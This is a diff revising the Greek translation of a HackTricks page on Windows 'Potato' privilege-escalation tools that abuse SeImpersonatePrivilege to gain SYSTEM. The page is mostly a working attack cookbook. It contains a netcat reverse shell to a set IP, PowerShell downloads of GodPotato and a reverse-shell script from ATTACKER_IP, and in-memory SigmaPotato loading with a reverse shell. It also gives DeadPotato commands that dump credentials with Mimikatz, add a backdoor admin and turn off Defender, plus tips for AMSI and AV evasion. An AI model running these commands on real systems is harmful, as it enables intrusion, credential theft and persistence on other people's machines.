@@ -3,12 +3,12 @@
 {{#include ../../banners/hacktricks-training.md}}
 
 > [!WARNING]
-> Το **JuicyPotato δεν λειτουργεί** σε Windows Server 2019 και σε Windows 10 build 1809 και νεότερες εκδόσεις. Ωστόσο, τα [**PrintSpoofer**](https://github.com/itm4n/PrintSpoofer)**,** [**RoguePotato**](https://github.com/antonioCoco/RoguePotato)**,** [**SharpEfsPotato**](https://github.com/bugch3ck/SharpEfsPotato)**,** [**GodPotato**](https://github.com/BeichenDream/GodPotato)**,** [**EfsPotato**](https://github.com/zcgonvh/EfsPotato)**,** [**DCOMPotato**](https://github.com/zcgonvh/DCOMPotato)** μπορούν να αξιοποιήσουν τα ίδια privileges και να αποκτήσουν πρόσβαση επιπέδου `NT AUTHORITY\SYSTEM`**. Αυτή η [ανάρτηση στο blog](https://itm4n.github.io/printspoofer-abusing-impersonate-privileges/) αναλύει διεξοδικά το εργαλείο `PrintSpoofer`, το οποίο μπορεί να χρησιμοποιηθεί για κατάχρηση των impersonation privileges σε συστήματα Windows 10 και Server 2019, στα οποία το JuicyPotato δεν λειτουργεί πλέον.<sup>[[1]](#references)[[2]](#references)[[3]](#references)[[4]](#references)[[5]](#references)[[6]](#references)[[7]](#references)</sup>
+> **Το JuicyPotato δεν λειτουργεί** στα Windows Server 2019 και στις εκδόσεις Windows 10 build 1809 και μεταγενέστερες. Ωστόσο, [**το PrintSpoofer**](https://github.com/itm4n/PrintSpoofer), [**το RoguePotato**](https://github.com/antonioCoco/RoguePotato), [**το SharpEfsPotato**](https://github.com/bugch3ck/SharpEfsPotato), [**το GodPotato**](https://github.com/BeichenDream/GodPotato), [**το EfsPotato**](https://github.com/zcgonvh/EfsPotato), [**το DCOMPotato**](https://github.com/zcgonvh/DCOMPotato) μπορούν να χρησιμοποιηθούν για να **αξιοποιήσουν τα ίδια δικαιώματα και να αποκτήσουν πρόσβαση επιπέδου `NT AUTHORITY\SYSTEM`** . Αυτή η [ανάρτηση ιστολογίου](https://itm4n.github.io/printspoofer-abusing-impersonate-privileges/) αναλύει διεξοδικά το εργαλείο `PrintSpoofer`, το οποίο μπορεί να χρησιμοποιηθεί για την κατάχρηση δικαιωμάτων πλαστοπροσωπίας σε συστήματα Windows 10 και Server 2019, όπου το JuicyPotato δεν λειτουργεί πλέον.<sup>[[1]](#references)[[2]](#references)[[3]](#references)[[4]](#references)[[5]](#references)[[6]](#references)[[7]](#references)</sup>
 
 > [!TIP]
-> Μια σύγχρονη εναλλακτική που συντηρείται συχνά το 2024–2025 είναι το SigmaPotato (fork του GodPotato), το οποίο προσθέτει χρήση in-memory/.NET reflection και εκτεταμένη υποστήριξη λειτουργικών συστημάτων. Δείτε παρακάτω τη γρήγορη χρήση και το repo στις References.
+> Μια σύγχρονη εναλλακτική λύση που συντηρείται συχνά το 2024–2025 είναι το SigmaPotato (ένα fork του GodPotato), το οποίο προσθέτει χρήση reflection στη μνήμη/.NET και διευρυμένη υποστήριξη λειτουργικών συστημάτων. Δείτε παρακάτω μια σύντομη περιγραφή χρήσης και το αποθετήριο στην ενότητα Αναφορές.
 
-Σχετικές σελίδες για το υπόβαθρο και τις χειροκίνητες τεχνικές:
+Σχετικές σελίδες για το υπόβαθρο και τις μη αυτόματες τεχνικές:
 
 {{#ref}}
 seimpersonate-from-high-to-system.md
@@ -22,30 +22,30 @@ from-high-integrity-to-system-with-name-pipes.md
 privilege-escalation-abusing-tokens.md
 {{#endref}}
 
-## Προϋποθέσεις και συνήθεις παγίδες
+## <span class="translation-source-anchor" id="requirements-and-common-gotchas"></span>Απαιτήσεις και συνήθη προβλήματα
 
-Όλες οι παρακάτω τεχνικές βασίζονται στην κατάχρηση μιας privileged υπηρεσίας που υποστηρίζει impersonation, από περιβάλλον που διαθέτει ένα από τα εξής privileges:
+Όλες οι παρακάτω τεχνικές βασίζονται στην κατάχρηση μιας προνομιούχας υπηρεσίας που υποστηρίζει πλαστοπροσωπία, από περιβάλλον που διαθέτει ένα από τα εξής δικαιώματα:
 
 - SeImpersonatePrivilege (το συνηθέστερο) ή SeAssignPrimaryTokenPrivilege
-- Δεν απαιτείται High integrity, εφόσον το token διαθέτει ήδη SeImpersonatePrivilege (κάτι συνηθισμένο για πολλούς service accounts, όπως IIS AppPool, MSSQL κ.λπ.)
+- Δεν απαιτείται υψηλό επίπεδο ακεραιότητας, αν το διακριτικό διαθέτει ήδη SeImpersonatePrivilege (όπως συμβαίνει συνήθως με πολλούς λογαριασμούς υπηρεσιών, όπως οι IIS AppPool, MSSQL κ.λπ.)
 
-Γρήγορος έλεγχος των privileges:
+Γρήγορος έλεγχος δικαιωμάτων:
 
 ```cmd
 whoami /priv | findstr /i impersonate
 ```
 
-Σημειώσεις λειτουργίας:
+Λειτουργικές σημειώσεις:
 
-- Αν το shell σας εκτελείται με περιορισμένο token χωρίς SeImpersonatePrivilege (συνηθισμένο για Local Service/Network Service σε ορισμένα περιβάλλοντα), επαναφέρετε τα προεπιλεγμένα δικαιώματα του λογαριασμού μέσω του FullPowers και, στη συνέχεια, εκτελέστε ένα Potato. Παράδειγμα: `FullPowers.exe -c "cmd /c whoami /priv" -z`<sup>[[10]](#references)[[11]](#references)</sup>
-- Ένα process token μπορεί να έχει λιγότερα δικαιώματα από ένα άλλο token για τον ίδιο service account ή την ίδια logon session. Σε ορισμένες διαμορφώσεις, ένας named-pipe client στην ίδια session μπορεί να εκθέσει διαφορετικό token με SeImpersonatePrivilege, αλλά τα `RequiredPrivileges` που έχουν ρυθμιστεί για την υπηρεσία και το `whoami /priv` περιγράφουν διαφορετικά πράγματα και δεν αποδεικνύουν ότι υπάρχει διαθέσιμο τέτοιο token. Επαληθεύστε το πραγματικό token πριν εξετάσετε τη χρήση διαδρομής impersonation.
-- Το PrintSpoofer χρειάζεται να εκτελείται η υπηρεσία Print Spooler και να είναι προσβάσιμη μέσω του τοπικού RPC endpoint (spoolss). Σε hardened περιβάλλοντα όπου το Spooler είναι απενεργοποιημένο μετά το PrintNightmare, προτιμήστε τα RoguePotato/GodPotato/DCOMPotato/EfsPotato.
-- Το RoguePotato απαιτεί OXID resolver προσβάσιμο μέσω TCP/135. Αν η εξερχόμενη κίνηση είναι αποκλεισμένη, χρησιμοποιήστε redirector/port-forwarder (δείτε το παρακάτω παράδειγμα). Ελέγξτε ποιες σημαίες υποστηρίζει το build που χρησιμοποιείτε.
-- Τα EfsPotato/SharpEfsPotato κάνουν abuse το MS-EFSR· αν ένα pipe είναι αποκλεισμένο, δοκιμάστε εναλλακτικά pipes (lsarpc, efsrpc, samr, lsass, netlogon).
-- Το σφάλμα 0x6d3 κατά τη διάρκεια του RpcBindingSetAuthInfo συνήθως υποδεικνύει άγνωστη/μη υποστηριζόμενη υπηρεσία authentication RPC· δοκιμάστε διαφορετικό pipe/transport ή βεβαιωθείτε ότι εκτελείται η υπηρεσία-στόχος.
-- Τα «kitchen-sink» forks όπως το DeadPotato περιλαμβάνουν επιπλέον payload modules (Mimikatz/SharpHound/Defender off) που γράφουν στον δίσκο· αναμένετε υψηλότερη πιθανότητα εντοπισμού από EDR σε σύγκριση με τα slim originals.
+- Αν το κέλυφός σας εκτελείται με περιορισμένο διακριτικό που δεν διαθέτει SeImpersonatePrivilege (κάτι συνηθισμένο για τις υπηρεσίες Local Service/Network Service σε ορισμένα περιβάλλοντα), επαναφέρετε τα προεπιλεγμένα δικαιώματα του λογαριασμού με το FullPowers και, στη συνέχεια, εκτελέστε ένα Potato. Παράδειγμα: `FullPowers.exe -c "cmd /c whoami /priv" -z`<sup>[[10]](#references)[[11]](#references)</sup>
+- Το διακριτικό μιας διεργασίας μπορεί να έχει λιγότερα δικαιώματα από ένα άλλο διακριτικό για τον ίδιο λογαριασμό υπηρεσίας ή την ίδια περίοδο σύνδεσης. Σε ορισμένες διαμορφώσεις, ένας πελάτης named pipe στην ίδια περίοδο σύνδεσης μπορεί να εκθέσει διαφορετικό διακριτικό με SeImpersonatePrivilege, αλλά το ρυθμισμένο `RequiredPrivileges` της υπηρεσίας και το `whoami /priv` περιγράφουν διαφορετικά πράγματα και δεν αποδεικνύουν ότι υπάρχει διαθέσιμο τέτοιο διακριτικό. Επαληθεύστε το πραγματικό διακριτικό προτού εξετάσετε μια διαδρομή πλαστοπροσωπίας.
+- Το PrintSpoofer χρειάζεται να εκτελείται η υπηρεσία Print Spooler και να είναι προσβάσιμη μέσω του τοπικού τελικού σημείου RPC (spoolss). Σε ενισχυμένα περιβάλλοντα όπου η υπηρεσία Spooler είναι απενεργοποιημένη μετά το PrintNightmare, προτιμήστε τα RoguePotato/GodPotato/DCOMPotato/EfsPotato.
+- Το RoguePotato απαιτεί έναν προσβάσιμο επιλυτή OXID στη θύρα TCP/135. Αν η εξερχόμενη κίνηση είναι αποκλεισμένη, χρησιμοποιήστε ανακατεύθυνση/προώθηση θύρας (δείτε το παρακάτω παράδειγμα). Ελέγξτε τις σημαίες που υποστηρίζει η έκδοση που χρησιμοποιείτε.
+- Τα EfsPotato/SharpEfsPotato εκμεταλλεύονται το MS-EFSR· αν έχει αποκλειστεί ένας αγωγός, δοκιμάστε εναλλακτικούς αγωγούς (lsarpc, efsrpc, samr, lsass, netlogon).
+- Το σφάλμα 0x6d3 κατά το RpcBindingSetAuthInfo συνήθως υποδεικνύει άγνωστη/μη υποστηριζόμενη υπηρεσία ελέγχου ταυτότητας RPC· δοκιμάστε διαφορετικό αγωγό/μέσο μεταφοράς ή βεβαιωθείτε ότι εκτελείται η υπηρεσία προορισμού.
+- Τα fork «όλα σε ένα», όπως το DeadPotato, περιλαμβάνουν πρόσθετες μονάδες ωφέλιμου φορτίου (Mimikatz/SharpHound/απενεργοποίηση Defender) που εγγράφουν στον δίσκο· αναμένετε υψηλότερη πιθανότητα εντοπισμού από EDR σε σύγκριση με τις λιτές αρχικές εκδόσεις.
 
-## Γρήγορη επίδειξη
+## <span class="translation-source-anchor" id="quick-demo"></span>Γρήγορη επίδειξη
 
 ### PrintSpoofer
 
@@ -64,8 +64,8 @@ NULL
 
 ```
 
-Σημειώσεις:
-- Μπορείτε να χρησιμοποιήσετε το -i για να ξεκινήσετε μια διαδραστική διεργασία στην τρέχουσα κονσόλα ή το -c για να εκτελέσετε μια one-liner.
+Notes:
+- Μπορείτε να χρησιμοποιήσετε το -i για να ξεκινήσετε μια διαδραστική διεργασία στην τρέχουσα κονσόλα ή το -c για να εκτελέσετε μια εντολή σε μία γραμμή.
 - Απαιτείται η υπηρεσία Spooler. Αν είναι απενεργοποιημένη, αυτό θα αποτύχει.
 
 ### RoguePotato
@@ -74,9 +74,9 @@ NULL
 c:\RoguePotato.exe -r 10.10.10.10 -e "cmd.exe /c whoami" -l 9999
 ```
 
-Στο [upstream usage](https://github.com/antonioCoco/RoguePotato#usage), το `-e` ορίζει την εντολή, το `-l` επιλέγει την τοπική θύρα resolver και το προαιρετικό `-c` επιλέγει ένα CLSID. Αν η ενεργοποίηση COM ξεκινήσει μια υπηρεσία της οποίας η διαδρομή εκτελέσιμου αρχείου έχει ήδη τροποποιηθεί, αυτή η υπηρεσία μπορεί να εκτελέσει την αλλαγμένη εντολή της ανεξάρτητα από το token impersonation· ελέγξτε τη ρύθμιση παραμέτρων της υπηρεσίας προτού αποδώσετε την παρατηρούμενη εκτέλεση ως SYSTEM σε αυτήν την τεχνική.
+Στη [χρήση του upstream](https://github.com/antonioCoco/RoguePotato#usage), το `-e` καθορίζει την εντολή, το `-l` επιλέγει τη θύρα του τοπικού resolver και το προαιρετικό `-c` επιλέγει ένα CLSID. Αν η ενεργοποίηση COM ξεκινήσει μια υπηρεσία της οποίας η διαδρομή εκτελέσιμου αρχείου είχε ήδη τροποποιηθεί, αυτή η υπηρεσία μπορεί να εκτελέσει την αλλαγμένη εντολή της ανεξάρτητα από την πλαστοπροσωπία διακριτικού· ελέγξτε τη διαμόρφωση της υπηρεσίας προτού αποδώσετε την παρατηρούμενη εκτέλεση ως SYSTEM σε αυτήν την τεχνική.
 
-Αν η εξερχόμενη κίνηση στη θύρα 135 είναι αποκλεισμένη, ανακατευθύνετε τον OXID resolver μέσω socat στο redirector σας:<sup>[[9]](#references)</sup>
+Αν η εξερχόμενη θύρα 135 είναι αποκλεισμένη, ανακατευθύνετε τον resolver OXID μέσω socat στον ανακατευθυντή σας:<sup>[[9]](#references)</sup>
 
 ```bash
 # On attacker redirector (must listen on TCP/135 and forward to victim:9999)
@@ -88,22 +88,22 @@ RoguePotato.exe -r REDIRECTOR_IP -e "cmd.exe /c whoami" -l 9999
 
 ### PrintNotifyPotato
 
-Το PrintNotifyPotato είναι ένα νεότερο COM abuse primitive που κυκλοφόρησε στα τέλη του 2022 και στοχεύει την υπηρεσία **PrintNotify** αντί για το Spooler/BITS. Το binary δημιουργεί μια παρουσία του COM server PrintNotify, αντικαθιστά το `IUnknown` με ένα πλαστό αντικείμενο και, στη συνέχεια, ενεργοποιεί ένα προνομιούχο callback μέσω του `CreatePointerMoniker`. Όταν η υπηρεσία PrintNotify (που εκτελείται ως **SYSTEM**) συνδέεται ξανά, η διεργασία αντιγράφει το token που επιστρέφεται και εκκινεί το παρεχόμενο payload με πλήρη προνόμια.<sup>[[13]](#references)</sup>
+Το PrintNotifyPotato είναι μια νεότερη τεχνική κατάχρησης COM, που κυκλοφόρησε στα τέλη του 2022 και στοχεύει την υπηρεσία **PrintNotify** αντί για τις Spooler/BITS. Το δυαδικό αρχείο δημιουργεί ένα στιγμιότυπο του διακομιστή COM PrintNotify, αντικαθιστά ένα ψεύτικο `IUnknown` και, στη συνέχεια, ενεργοποιεί μια προνομιακή επανάκληση μέσω του `CreatePointerMoniker`. Όταν η υπηρεσία PrintNotify (που εκτελείται ως **SYSTEM**) συνδέεται ξανά, η διεργασία αντιγράφει το επιστρεφόμενο διακριτικό και εκκινεί το παρεχόμενο ωφέλιμο φορτίο με πλήρη δικαιώματα.<sup>[[13]](#references)</sup>
 
-Βασικές λειτουργικές σημειώσεις:
+Βασικές επιχειρησιακές σημειώσεις:
 
 * Λειτουργεί σε Windows 10/11 και Windows Server 2012–2022, εφόσον είναι εγκατεστημένη η υπηρεσία Print Workflow/PrintNotify (υπάρχει ακόμη και όταν το παλαιότερο Spooler είναι απενεργοποιημένο μετά το PrintNightmare).
-* Απαιτεί το calling context να διαθέτει το **SeImpersonatePrivilege** (συνήθως σε λογαριασμούς υπηρεσιών IIS APPPOOL, MSSQL και scheduled-task).
-* Δέχεται είτε μια άμεση εντολή είτε interactive mode, ώστε να παραμείνετε μέσα στο αρχικό console. Παράδειγμα:
+* Απαιτείται το περιβάλλον εκτέλεσης της κλήσης να διαθέτει το **SeImpersonatePrivilege** (συνήθως ισχύει για λογαριασμούς υπηρεσιών IIS APPPOOL, MSSQL και προγραμματισμένων εργασιών).
+* Δέχεται είτε απευθείας εντολή είτε διαδραστική λειτουργία, ώστε να μπορείτε να παραμείνετε στην αρχική κονσόλα. Παράδειγμα:
 
   ```cmd
   PrintNotifyPotato.exe cmd /c "powershell -ep bypass -File C:\ProgramData\stage.ps1"
   PrintNotifyPotato.exe whoami
   ```
 
-* Επειδή βασίζεται αποκλειστικά σε COM, δεν απαιτούνται listeners για named pipes ή εξωτερικοί redirectors, καθιστώντας το άμεσο υποκατάστατο σε hosts όπου το Defender μπλοκάρει το RPC binding του RoguePotato.
+* Επειδή βασίζεται αποκλειστικά στο COM, δεν απαιτούνται ακροατές επώνυμων διοχετεύσεων ή εξωτερικοί ανακατευθυντές, γεγονός που το καθιστά άμεσο υποκατάστατο σε κεντρικούς υπολογιστές όπου το Defender αποκλείει τη σύνδεση RPC του RoguePotato.
 
-Operators όπως το Ink Dragon εκτελούν το PrintNotifyPotato αμέσως μετά την απόκτηση ViewState RCE στο SharePoint, για να μεταβούν από το worker `w3wp.exe` στο SYSTEM πριν εγκαταστήσουν το ShadowPad.<sup>[[14]](#references)</sup>
+Φορείς όπως η Ink Dragon εκτελούν το PrintNotifyPotato αμέσως μετά την απόκτηση RCE μέσω ViewState στο SharePoint, για να μεταβούν από τη διεργασία εργασίας `w3wp.exe` σε SYSTEM πριν εγκαταστήσουν το ShadowPad.<sup>[[14]](#references)</sup>
 
 ### SharpEfsPotato
 
@@ -145,7 +145,7 @@ CVE-2021-36942 patch bypass (EfsRpcEncryptFileSrv method) + alternative pipes su
 nt authority\system
 ```
 
-Συμβουλή: Αν ένα pipe αποτύχει ή το EDR το μπλοκάρει, δοκιμάστε τα άλλα υποστηριζόμενα pipes:
+Συμβουλή: Αν αποτύχει μία διοχέτευση ή την αποκλείσει το EDR, δοκιμάστε τις άλλες υποστηριζόμενες διοχετεύσεις:
 
 ```text
 EfsPotato <cmd> [pipe]
@@ -160,12 +160,12 @@ EfsPotato <cmd> [pipe]
 > GodPotato -cmd "nc -t -e C:\Windows\System32\cmd.exe 192.168.1.102 2012"
 ```
 
-Σημειώσεις:
+Notes:
 - Λειτουργεί σε Windows 8/8.1–11 και Server 2012–2022 όταν είναι διαθέσιμο το SeImpersonatePrivilege.
-- Κατεβάστε το binary που αντιστοιχεί στο εγκατεστημένο runtime (π.χ. `GodPotato-NET4.exe` σε σύγχρονο Server 2022).
-- Αν το αρχικό execution primitive είναι webshell/UI με σύντομα timeouts, αποθηκεύστε το payload ως script και ζητήστε από το GodPotato να το εκτελέσει αντί για μια μεγάλη inline command.<sup>[[12]](#references)</sup>
+- Χρησιμοποιήστε το δυαδικό αρχείο που αντιστοιχεί στο εγκατεστημένο περιβάλλον εκτέλεσης (π.χ. το `GodPotato-NET4.exe` σε σύγχρονο Server 2022).
+- Αν το αρχικό primitive εκτέλεσής σας είναι ένα webshell/UI με σύντομα χρονικά όρια, αποθηκεύστε το payload ως script και ζητήστε από το GodPotato να το εκτελέσει αντί για μια μεγάλη ενσωματωμένη εντολή.<sup>[[12]](#references)</sup>
 
-Γρήγορο μοτίβο staging από εγγράψιμο IIS webroot:
+Γρήγορο μοτίβο αποθήκευσης από εγγράψιμο webroot του IIS:
 
 ```powershell
 iwr http://ATTACKER_IP/GodPotato-NET4.exe -OutFile gp.exe
@@ -175,9 +175,9 @@ iwr http://ATTACKER_IP/shell.ps1 -OutFile shell.ps1  # contains your revshell
 
 ### DCOMPotato
 
-![image](https://github.com/user-attachments/assets/a3153095-e298-4a4b-ab23-b55513b60caa)
+![εικόνα](https://github.com/user-attachments/assets/a3153095-e298-4a4b-ab23-b55513b60caa)
 
-Το DCOMPotato παρέχει δύο παραλλαγές που στοχεύουν αντικείμενα DCOM υπηρεσιών τα οποία έχουν ως προεπιλογή το RPC_C_IMP_LEVEL_IMPERSONATE. Κάντε build ή χρησιμοποιήστε τα παρεχόμενα binaries και εκτελέστε την εντολή σας:
+Το DCOMPotato παρέχει δύο παραλλαγές που στοχεύουν αντικείμενα DCOM υπηρεσιών με προεπιλεγμένο επίπεδο RPC_C_IMP_LEVEL_IMPERSONATE. Δημιουργήστε ή χρησιμοποιήστε τα παρεχόμενα δυαδικά αρχεία και εκτελέστε την εντολή σας:
 
 ```cmd
 # PrinterNotify variant
@@ -187,9 +187,9 @@ PrinterNotifyPotato.exe "cmd /c whoami"
 McpManagementPotato.exe "cmd /c whoami"
 ```
 
-### SigmaPotato (ενημερωμένο fork του GodPotato)
+### <span class="translation-source-anchor" id="sigmapotato-updated-godpotato-fork"></span>SigmaPotato (ενημερωμένο fork του GodPotato)
 
-Το SigmaPotato προσθέτει σύγχρονες ευκολίες, όπως εκτέλεση στη μνήμη μέσω .NET reflection και ένα helper για reverse shell στο PowerShell.<sup>[[8]](#references)</sup>
+Το SigmaPotato προσθέτει σύγχρονες ευκολίες, όπως εκτέλεση στη μνήμη μέσω .NET reflection και βοηθητικό πρόγραμμα PowerShell reverse shell.<sup>[[8]](#references)</sup>
 
 ```powershell
 # Load and execute from memory (no disk touch)
@@ -200,23 +200,23 @@ McpManagementPotato.exe "cmd /c whoami"
 [SigmaPotato]::Main(@("--revshell","ATTACKER_IP","4444"))
 ```
 
-Επιπλέον δυνατότητες στις εκδόσεις 2024–2025 (v1.2.x):
-- Ενσωματωμένο flag για reverse shell `--revshell` και κατάργηση του ορίου των 1024 χαρακτήρων του PowerShell, ώστε να μπορείτε να εκτελείτε μεγάλα payloads που παρακάμπτουν το AMSI με μία κίνηση.
-- Σύνταξη συμβατή με reflection (`[SigmaPotato]::Main()`), καθώς και ένα στοιχειώδες τέχνασμα αποφυγής AV μέσω `VirtualAllocExNuma()` για να ξεγελά απλές ευρετικές μεθόδους.
-- Ξεχωριστό `SigmaPotatoCore.exe`, μεταγλωττισμένο με .NET 2.0 για περιβάλλοντα PowerShell Core.
+Πρόσθετα προνόμια στις εκδόσεις 2024–2025 (v1.2.x):
+- Ενσωματωμένη σημαία reverse shell `--revshell` και κατάργηση του ορίου των 1024 χαρακτήρων του PowerShell, ώστε να μπορείτε να εκτελείτε μεγάλα payload που παρακάμπτουν το AMSI μονομιάς.
+- Σύνταξη φιλική προς το Reflection (`[SigmaPotato]::Main()`), καθώς και ένα στοιχειώδες τέχνασμα αποφυγής AV μέσω του `VirtualAllocExNuma()` για να παραπλανώνται απλές ευρετικές μέθοδοι.
+- Ξεχωριστό `SigmaPotatoCore.exe`, μεταγλωττισμένο για .NET 2.0, για περιβάλλοντα PowerShell Core.
 
-### DeadPotato (επανεργασία του GodPotato του 2024 με modules)
+### <span class="translation-source-anchor" id="deadpotato-2024-godpotato-rework-with-modules"></span>DeadPotato (ανανεωμένη έκδοση του GodPotato του 2024 με modules)
 
-Το DeadPotato διατηρεί την αλυσίδα impersonation OXID/DCOM του GodPotato, αλλά ενσωματώνει βοηθητικά εργαλεία post-exploitation, ώστε οι operators να μπορούν αμέσως να αποκτήσουν SYSTEM και να εκτελέσουν ενέργειες persistence/collection χωρίς πρόσθετα εργαλεία.<sup>[[15]](#references)</sup>
+Το DeadPotato διατηρεί την αλυσίδα πλαστοπροσωπίας OXID/DCOM του GodPotato, αλλά ενσωματώνει βοηθητικά εργαλεία μετά την εκμετάλλευση, ώστε οι χειριστές να μπορούν να αποκτήσουν αμέσως δικαιώματα SYSTEM και να εκτελέσουν ενέργειες διατήρησης πρόσβασης/συλλογής χωρίς πρόσθετα εργαλεία.<sup>[[15]](#references)</sup>
 
-Συνηθισμένα modules (όλα απαιτούν SeImpersonatePrivilege):
+Συνήθεις λειτουργικές μονάδες (απαιτούν όλες το SeImpersonatePrivilege):
 
-- `-cmd "<cmd>"` — εκτέλεση αυθαίρετης εντολής ως SYSTEM.
+- `-cmd "<cmd>"` — εκκίνηση οποιασδήποτε εντολής ως SYSTEM.
 - `-rev <ip:port>` — γρήγορο reverse shell.
-- `-newadmin user:pass` — δημιουργία τοπικού λογαριασμού διαχειριστή για persistence.
-- `-mimi sam|lsa|all` — αποθήκευση στον δίσκο και εκτέλεση του Mimikatz για εξαγωγή διαπιστευτηρίων (γράφει στον δίσκο, προκαλεί θόρυβο).
+- `-newadmin user:pass` — δημιουργία τοπικού διαχειριστή για διατήρηση πρόσβασης.
+- `-mimi sam|lsa|all` — απόθεση και εκτέλεση του Mimikatz για εξαγωγή διαπιστευτηρίων (εγγράφει στον δίσκο και είναι θορυβώδες).
 - `-sharphound` — εκτέλεση συλλογής SharpHound ως SYSTEM.
-- `-defender off` — απενεργοποίηση της προστασίας πραγματικού χρόνου του Defender (προκαλεί πολύ θόρυβο).
+- `-defender off` — απενεργοποίηση της προστασίας πραγματικού χρόνου του Defender (πολύ θορυβώδες).
 
 Παραδείγματα μονογραμμικών εντολών:
 
@@ -231,11 +231,11 @@ DeadPotato.exe -newadmin pwned:P@ssw0rd!
 DeadPotato.exe -sharphound
 ```
 
-Επειδή περιλαμβάνει επιπλέον binaries, αναμένετε περισσότερα AV/EDR alerts· χρησιμοποιήστε τα πιο ελαφριά GodPotato/SigmaPotato όταν προέχει το stealth.
+Επειδή περιλαμβάνει επιπλέον δυαδικά αρχεία, αναμένετε περισσότερες επισημάνσεις από AV/EDR· χρησιμοποιήστε το πιο ελαφρύ GodPotato/SigmaPotato όταν προέχει η απόκρυψη.
 
 ## <span class="translation-source-anchor" id="references"></span>Πηγές
 
-- [1] [PrintSpoofer – Κατάχρηση προνομίων impersonation στα Windows 10 και Server 2019](https://itm4n.github.io/printspoofer-abusing-impersonate-privileges/)
+- [1] [PrintSpoofer – Κατάχρηση δικαιωμάτων πλαστοπροσωπίας στα Windows 10 και Server 2019](https://itm4n.github.io/printspoofer-abusing-impersonate-privileges/)
 - [2] [itm4n/PrintSpoofer](https://github.com/itm4n/PrintSpoofer)
 - [3] [antonioCoco/RoguePotato](https://github.com/antonioCoco/RoguePotato)
 - [4] [bugch3ck/SharpEfsPotato](https://github.com/bugch3ck/SharpEfsPotato)
@@ -243,12 +243,12 @@ DeadPotato.exe -sharphound
 - [6] [zcgonvh/EfsPotato](https://github.com/zcgonvh/EfsPotato)
 - [7] [zcgonvh/DCOMPotato](https://github.com/zcgonvh/DCOMPotato)
 - [8] [tylerdotrar/SigmaPotato](https://github.com/tylerdotrar/SigmaPotato)
-- [9] [Τέλος το JuicyPotato; Παλιά ιστορία, καλώς ήρθες RoguePotato](https://decoder.cloud/2020/05/11/no-more-juicypotato-old-story-welcome-roguepotato/)
-- [10] [FullPowers – Επαναφορά των προεπιλεγμένων προνομίων token για λογαριασμούς υπηρεσιών](https://github.com/itm4n/FullPowers)
-- [11] [HTB: Media — WMP NTLM leak → NTFS junction προς webroot RCE → FullPowers + GodPotato για SYSTEM](https://0xdf.gitlab.io/2025/09/04/htb-media.html)
-- [12] [HTB: Job — LibreOffice macro → IIS webshell → GodPotato για SYSTEM](https://0xdf.gitlab.io/2026/01/26/htb-job.html)
+- [9] [Όχι πια JuicyPotato; Παλιές ιστορίες, καλώς ήρθες RoguePotato](https://decoder.cloud/2020/05/11/no-more-juicypotato-old-story-welcome-roguepotato/)
+- [10] [FullPowers – Επαναφορά προεπιλεγμένων δικαιωμάτων διακριτικού για λογαριασμούς υπηρεσιών](https://github.com/itm4n/FullPowers)
+- [11] [HTB: Media — διαρροή NTLM μέσω WMP → σύνδεσμος διακλάδωσης NTFS προς τον ριζικό κατάλογο του ιστού για RCE → FullPowers + GodPotato για SYSTEM](https://0xdf.gitlab.io/2025/09/04/htb-media.html)
+- [12] [HTB: Job — μακροεντολή LibreOffice → webshell IIS → GodPotato για SYSTEM](https://0xdf.gitlab.io/2026/01/26/htb-job.html)
 - [13] [BeichenDream/PrintNotifyPotato](https://github.com/BeichenDream/PrintNotifyPotato)
-- [14] [Check Point Research – Μέσα στον Ink Dragon: Αποκάλυψη του δικτύου relay και της εσωτερικής λειτουργίας μιας stealthy επιθετικής επιχείρησης](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
-- [15] [DeadPotato – Ανανεωμένη έκδοση του GodPotato με ενσωματωμένα post-ex modules](https://github.com/lypd0/DeadPotato)
+- [14] [Check Point Research – Μέσα στον Ink Dragon: Αποκάλυψη του δικτύου αναμετάδοσης και της εσωτερικής λειτουργίας μιας μυστικής επιθετικής επιχείρησης](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
+- [15] [DeadPotato – Ανασχεδιασμός του GodPotato με ενσωματωμένες μονάδες post-ex](https://github.com/lypd0/DeadPotato)
 
 {{#include ../../banners/hacktricks-training.md}}
